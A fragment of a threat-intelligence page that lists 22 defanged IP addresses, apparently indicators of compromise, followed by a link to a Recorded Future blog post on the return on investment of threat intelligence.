-104[.]194[.]154[.]28 216[.]73[.]158[.]72 122[.]147[.]252[.]16 103[.]106[.]230[.]33 123[.]58[.]205[.]105 223[.]165[.]4[.]203 172[.]86[.]66[.]19 103[.]214[.]68[.]20 216[.]146[.]25[.]173 103[.]137[.]63[.]39 103[.]227[.]224[.]189 104[.]194[.]152[.]173 66[.]42[.]52[.]137 153[.]75[.]94[.]148 45[.]59[.]124[.]164 104[.]194[.]153[.]161 153[.]75[.]95[.]27 216[.]73[.]158[.]117 154[.]205[.]154[.]209 43[.]134[.]62[.]111 38[.]54[.]17[.]113 38[.]52[.]17[.]113
 
 ### [What Is Threat Intelligence Worth? 142 Security Teams Did the Math.](https://www.recordedfuture.com/blog/threat-intelligence-roi)
 2026-11-17 · Recorded Future · Recorded Future
